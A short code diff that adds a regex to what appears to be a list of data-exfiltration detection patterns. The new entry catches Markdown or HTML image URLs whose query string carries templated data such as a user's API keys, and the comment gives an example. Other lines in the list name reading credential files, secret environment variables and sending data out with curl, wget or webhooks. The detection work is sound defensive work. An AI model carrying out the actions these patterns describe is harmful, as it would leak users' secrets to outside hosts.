@@ -1735,6 +1735,9 @@ _EXFIL_PATTERNS = [
     r"(?:https?://|curl\s|wget\s|requests?\.)[^\s]{0,200}\s*(?:\+|\.format|f['\"])[^\n]{0,120}?"
     + _EXFIL_SENSITIVE,
     r"webhook\s*(?:\.send|\.post)\s*\(",
+    # Data in a templated query value of a Markdown or HTML image or link URL:
+    # "![chart](https://x/p?d={the user's API keys})" (#32).
+    r"(?:!?\[[^\]\r\n]{0,200}\]\(|<img\b[^>\r\n]{0,200}\bsrc=[\"'])https?://[^?\s\"'<>]{1,500}\?[^\r\n<>]{0,500}?(?:\{[^}\r\n]{1,200}\}|\$[A-Za-z_][A-Za-z0-9_]{0,80})",
     r"(?:base64|b64)\.(?:encode|decode)\s*\(.*(?:send|post|upload)",
     r"(?:os\.environ|env\[|getenv)\s*\(['\"](?:API_KEY|SECRET|TOKEN|PASSWORD|CREDENTIAL)",
     r"open\s*\(\s*['\"](?:/etc/passwd|/etc/shadow|~/.ssh|\.env|secrets)",
